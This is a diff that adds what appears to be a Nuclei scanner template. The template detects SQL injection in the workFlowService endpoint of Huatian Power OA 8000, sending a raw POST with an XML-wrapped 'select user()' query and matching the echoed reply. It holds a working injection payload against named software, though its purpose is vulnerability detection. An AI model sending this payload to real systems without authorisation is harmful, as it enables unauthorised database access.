@@ -1,0 +1,33 @@
+id: huatian-oa8000-sqli
+info:
+  name: Huatian Power OA 8000 workFlowService - SQL injection
+  severity: critical
+  tags:
+  - huatian
+  - oa
+  - sqli
+  - vuln
+requests:
+- raw:
+  - 'POST /OAapp/bfapp/buffalo/workFlowService HTTP/1.1
+
+    Host: {{Hostname}}
+
+
+    <buffalo-call>
+
+    <method>getDataListForTree</method>
+
+    <string>select user()</string>
+
+    </buffalo-call>
+
+    '
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - status_code == 200
+    - contains(content_type, "text/xml")
+    - contains_all(body,"<buffalo-reply>" ,"<string>user()")
+    condition: and
